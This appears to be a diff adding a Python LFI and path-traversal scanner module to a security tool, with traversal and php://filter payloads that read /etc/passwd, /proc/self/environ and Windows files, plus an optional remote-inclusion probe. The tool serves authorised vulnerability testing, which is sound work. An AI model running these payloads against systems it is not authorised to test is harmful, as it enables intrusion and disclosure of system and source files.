@@ -1,0 +1,346 @@
+"""
+LFI / Path Traversal Tester Module for DBAS.
+
+Tests URL parameters and form fields commonly wired to server-side file
+inclusion (e.g. ?page=, ?file=, ?template=, ?include=) for local file
+inclusion and directory traversal, plus a lightweight, honestly-scoped
+remote file inclusion (RFI) check.
+
+Detection method — three tiers, in decreasing order of certainty:
+
+  1. Direct file-content disclosure: traversal payloads targeting well-known
+     files (/etc/passwd, windows/win.ini, /proc/self/environ) whose content
+     has an unmistakable, hard-to-fake format. A match here is a CONFIRMED
+     finding — nothing else produces "root:x:0:0:root" in a response body.
+
+  2. PHP wrapper source disclosure (php://filter/convert.base64-encode/):
+     if the original parameter value looks like a local script path, this
+     often bypasses naive extension/content filters that would block a
+     literal ../../../etc/passwd. A response that decodes from base64 into
+     recognizable PHP/HTML source is CONFIRMED source-code disclosure.
+
+  3. RFI: like SSRF, blind RFI needs an internet-reachable callback to
+     confirm conclusively. If config["ssrf_callback_url"] is set (shared
+     with SSRFTesterModule — same requirement, same operator-owned service),
+     DBAS injects it as a candidate "page"/"template" value and reports that
+     a probe was sent, without claiming to have verified it — see
+     ssrf_tester.py's docstring for why that honesty matters here too.
+
+This does NOT attempt to escalate an LFI into remote code execution (e.g.
+log poisoning, php://filter chain RCE, session file inclusion) — that's a
+manual, target-specific exploitation step for a human tester once LFI is
+confirmed, not something to automate against a live target during a scan.
+"""
+
+import sys
+import os
+import re
+import base64
+import requests
+import urllib3
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+from urllib.parse import urlparse, parse_qs, urlencode, urlunparse
+
+sys.path.append(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+from modules.base import BaseModule, discover_forms
+
+
+# Parameter/field names commonly wired to a server-side file include.
+LFI_PARAM_NAMES = [
+    "page", "file", "template", "include", "path", "doc", "document",
+    "folder", "root", "pg", "style", "pdf", "view", "content", "layout",
+    "cat", "action", "board", "detail", "lang", "language", "locale",
+    "module", "conf", "config", "load", "read", "show", "display", "name",
+]
+GUESSED_PARAM_NAMES = ["page", "file", "template", "include", "path", "view"]
+
+# (os_label, target_relative_path, [content-signature regexes]).
+# Signatures are chosen to be format-specific enough that they can't
+# plausibly appear in an ordinary web page by coincidence.
+FILE_TARGETS = [
+    ("Linux", "etc/passwd", [r"root:.*?:0:0:", r"daemon:.*?:/(usr/sbin|sbin)"]),
+    ("Linux", "proc/self/environ", [r"PATH=[^\s\x00]*", r"HOSTNAME=[^\s\x00]*"]),
+    ("Linux", "proc/version", [r"linux version \d+\.\d+"]),
+    ("Windows", "windows/win.ini", [r"\[fonts\]", r"for 16-bit app support"]),
+    ("Windows", "boot.ini", [r"\[boot loader\]", r"\[operating systems\]"]),
+]
+
+# Trimmed to the highest-value distinct bypass CLASSES rather than every
+# encoding variant — the full cross-product of every prefix style x every
+# depth x every target file (which an earlier draft of this module used)
+# came to 160+ requests per parameter, which doesn't scale across a
+# multi-page crawl with several candidate parameters per page.
+TRAVERSAL_PREFIXES = [
+    "../",     # plain
+    "..%2f",   # URL-encoded separator (bypasses a raw "../" string filter)
+    "....//",  # strips-one-".." filter bypass
+]
+TRAVERSAL_DEPTHS = [4, 8]
+
+ABSOLUTE_PATH_TARGETS = [
+    "/etc/passwd", "/proc/self/environ", "/proc/version",
+    "C:\\Windows\\win.ini", "C:\\boot.ini",
+]
+
+CSRF_TOKEN_HINT = re.compile(r"csrf|token|nonce", re.I)
+
+
+def _build_traversal_payloads(relative_path: str) -> list:
+    payloads = []
+    for prefix in TRAVERSAL_PREFIXES:
+        for depth in TRAVERSAL_DEPTHS:
+            payloads.append(prefix * depth + relative_path)
+    return payloads
+
+
+class LFITesterModule(BaseModule):
+    """
+    Module: LFI / Path Traversal Tester.
+    Tests for local file inclusion, directory traversal, PHP wrapper source
+    disclosure, and (with a configured callback URL) blind RFI.
+    """
+
+    def __init__(self, target: str, config: dict):
+        super().__init__(target, config)
+        self.req_timeout = self.config.get("lfi_timeout", 10)
+        self.callback_url = self.config.get("ssrf_callback_url", "")
+        self.session = self.get_http_session()
+
+    @property
+    def display_name(self):
+        return "LFI Tester"
+
+    def _detect_file_disclosure(self, response_text: str):
+        """Returns (os_label, target_path, matched_patterns) on a confirmed
+        content-signature match, else None."""
+        for os_label, rel_path, patterns in FILE_TARGETS:
+            hits = [p for p in patterns if re.search(p, response_text, re.IGNORECASE)]
+            if hits:
+                return os_label, rel_path, hits
+        return None
+
+    def _detect_php_source_disclosure(self, response_text: str):
+        """
+        Returns decoded source text if the response looks like base64 that
+        decodes into recognizable PHP/HTML/script source, else None. Used
+        for the php://filter/convert.base64-encode/ wrapper technique.
+        """
+        candidate = response_text.strip()
+        if len(candidate) < 20:
+            return None
+        # Must look like a base64 blob (allow surrounding whitespace/newlines
+        # a template might add, but not embedded HTML tags etc.)
+        stripped = re.sub(r"\s+", "", candidate)
+        if not re.fullmatch(r"[A-Za-z0-9+/]+=*", stripped):
+            return None
+        try:
+            decoded = base64.b64decode(stripped, validate=True).decode("utf-8", errors="replace")
+        except Exception:
+            return None
+        if re.search(r"<\?php|<html|<!DOCTYPE|function\s+\w+\s*\(", decoded, re.IGNORECASE):
+            return decoded
+        return None
+
+    def _test_param(self, base_url, param_name, params, file_targets=None, include_absolute=True):
+        """
+        file_targets/include_absolute let a guessed (not confirmed-present)
+        parameter be probed with a smaller, single-highest-value payload set
+        instead of the full matrix — mirrors ssrf_tester.py's GUESSED_PARAM_NAMES
+        approach for the same reason: guessing at every candidate name with
+        the full payload set doesn't scale across a multi-page crawl.
+        """
+        findings = []
+        original_value = ""
+        if isinstance(params.get(param_name), list):
+            original_value = params[param_name][0] if params[param_name] else ""
+
+        file_targets = file_targets if file_targets is not None else FILE_TARGETS
+
+        # Baseline: the page's normal response for this param, so a coincidental
+        # pre-existing match in ordinary page content doesn't get misreported.
+        parsed = urlparse(base_url)
+        try:
+            baseline_resp = self.session.get(base_url, timeout=self.req_timeout, verify=False)
+            baseline_text = baseline_resp.text
+        except requests.RequestException:
+            baseline_text = ""
+
+        # --- Tier 1: traversal + absolute-path file disclosure ---
+        candidates = []
+        for os_label, rel_path, _ in file_targets:
+            candidates.extend((os_label, p) for p in _build_traversal_payloads(rel_path))
+        if include_absolute:
+            for abs_path in ABSOLUTE_PATH_TARGETS:
+                candidates.append((None, abs_path))
+
+        confirmed_this_param = False
+        for _, payload in candidates:
+            if confirmed_this_param:
+                break
+            test_params = params.copy()
+            test_params[param_name] = [payload]
+            test_url = urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
+            try:
+                resp = self.session.get(test_url, timeout=self.req_timeout, verify=False)
+            except requests.RequestException:
+                continue
+
+            hit = self._detect_file_disclosure(resp.text)
+            if hit:
+                os_label, rel_path, matched = hit
+                # Guard against the signature already existing in the baseline
+                # (e.g. a page that happens to print environment-variable-like
+                # text normally) — require it to be ABSENT from baseline.
+                if any(re.search(p, baseline_text, re.IGNORECASE) for p in matched):
+                    continue
+                finding = {
+                    "type": "file_disclosure", "parameter": param_name,
+                    "payload": payload, "os": os_label, "target_file": rel_path,
+                    "matched_patterns": matched, "url": test_url,
+                }
+                findings.append(finding)
+                req_data = {"url": test_url, "method": "GET", "headers": dict(self.session.headers)}
+                self.log_poc_event(
+                    "LFI_File_Disclosure", req_data,
+                    f"LFI in param '{param_name}' — disclosed {rel_path} content "
+                    f"(matched: {', '.join(matched)})",
+                    severity="Critical"
+                )
+                confirmed_this_param = True
+
+        # --- Tier 2: PHP wrapper source disclosure, using the original value ---
+        if original_value and not confirmed_this_param:
+            wrapper_payload = f"php://filter/convert.base64-encode/resource={original_value}"
+            test_params = params.copy()
+            test_params[param_name] = [wrapper_payload]
+            test_url = urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
+            try:
+                resp = self.session.get(test_url, timeout=self.req_timeout, verify=False)
+                decoded = self._detect_php_source_disclosure(resp.text)
+                if decoded:
+                    finding = {
+                        "type": "php_source_disclosure", "parameter": param_name,
+                        "payload": wrapper_payload, "url": test_url,
+                        "decoded_preview": decoded[:200],
+                    }
+                    findings.append(finding)
+                    req_data = {"url": test_url, "method": "GET", "headers": dict(self.session.headers)}
+                    self.log_poc_event(
+                        "LFI_PHP_Source_Disclosure", req_data,
+                        f"LFI in param '{param_name}' via php://filter wrapper — disclosed source of "
+                        f"'{original_value}'",
+                        severity="Critical"
+                    )
+            except requests.RequestException:
+                pass
+
+        # --- Tier 3: RFI, only if operator supplied a callback URL ---
+        if self.callback_url:
+            test_params = params.copy()
+            test_params[param_name] = [self.callback_url]
+            test_url = urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
+            try:
+                self.session.get(test_url, timeout=self.req_timeout, verify=False)
+            except requests.RequestException:
+                pass
+            findings.append({
+                "type": "rfi_probe_sent", "parameter": param_name,
+                "payload": self.callback_url, "url": test_url,
+                "note": "RFI probe sent to the configured callback URL. DBAS cannot verify inbound "
+                        "hits on an external callback service — check it directly.",
+            })
+
+        return findings
+
+    def _test_forms(self, url):
+        findings = []
+        forms = discover_forms(self.session, url, timeout=self.req_timeout)
+        for form in forms:
+            action, method, base_data = form["action"], form["method"], form["base_data"]
+            lfi_fields = [f for f in form["testable_fields"] if f.lower() in LFI_PARAM_NAMES]
+            for field in lfi_fields:
+                for _, rel_path, patterns in FILE_TARGETS[:2]:  # etc/passwd + proc/self/environ cover most cases
+                    for payload in _build_traversal_payloads(rel_path)[:6]:  # keep form testing bounded
+                        form_data = base_data.copy()
+                        form_data[field] = payload
+                        try:
+                            if method == "POST":
+                                resp = self.session.post(action, data=form_data, timeout=self.req_timeout, verify=False)
+                            else:
+                                resp = self.session.get(action, params=form_data, timeout=self.req_timeout, verify=False)
+                        except requests.RequestException:
+                            continue
+                        hits = [p for p in patterns if re.search(p, resp.text, re.IGNORECASE)]
+                        if hits:
+                            finding = {
+                                "type": "file_disclosure", "field": field,
+                                "payload": payload, "target_file": rel_path,
+                                "matched_patterns": hits, "url": action, "method": method,
+                            }
+                            findings.append(finding)
+                            req_data = {"url": action, "method": method, "data": form_data}
+                            self.log_poc_event(
+                                "LFI_File_Disclosure", req_data,
+                                f"LFI in {method} form field '{field}' at {action} — disclosed "
+                                f"{rel_path} content",
+                                severity="Critical"
+                            )
+                            break
+                    else:
+                        continue
+                    break
+
+        return findings
+
+    def run(self):
+        print(f"    [LFI Tester] Starting LFI/path traversal tests on {self.target}...")
+
+        all_findings = []
+        urls_to_scan = [self.target]
+        crawled_list = self.config.get("crawled_pages_list", [])
+        for page in crawled_list:
+            if isinstance(page, dict):
+                url = page.get("url")
+                if url and url not in urls_to_scan:
+                    urls_to_scan.append(url)
+
+        print(f"    [LFI Tester] Derived {len(urls_to_scan)} endpoint(s) for LFI testing.")
+
+        for url in urls_to_scan:
+            parsed = urlparse(url)
+            params = parse_qs(parsed.query)
+            candidate_params = [p for p in params if p.lower() in LFI_PARAM_NAMES]
+
+            for param_name in candidate_params:
+                all_findings.extend(self._test_param(url, param_name, params))
+
+            base_url_no_query = urlunparse(parsed._replace(query=""))
+            for param_name in GUESSED_PARAM_NAMES:
+                if param_name in params:
+                    continue
+                all_findings.extend(self._test_param(
+                    base_url_no_query, param_name, {param_name: ["home"]},
+                    file_targets=FILE_TARGETS[:1], include_absolute=False,
+                ))
+
+            all_findings.extend(self._test_forms(url))
+
+        confirmed = [f for f in all_findings if f["type"] in ("file_disclosure", "php_source_disclosure")]
+        rfi_sent = [f for f in all_findings if f["type"] == "rfi_probe_sent"]
+
+        results = {
+            "confirmed": confirmed,
+            "rfi_probe_sent": rfi_sent,
+            "summary": "",
+        }
+
+        if confirmed:
+            results["summary"] = f"Found {len(confirmed)} CONFIRMED LFI/path traversal vulnerability(ies)"
+            results["vulnerable"] = True
+        else:
+            results["summary"] = "No LFI/path traversal vulnerabilities detected"
+            results["vulnerable"] = False
+
+        self.session.close()
+        self.results = results
+        return self.results
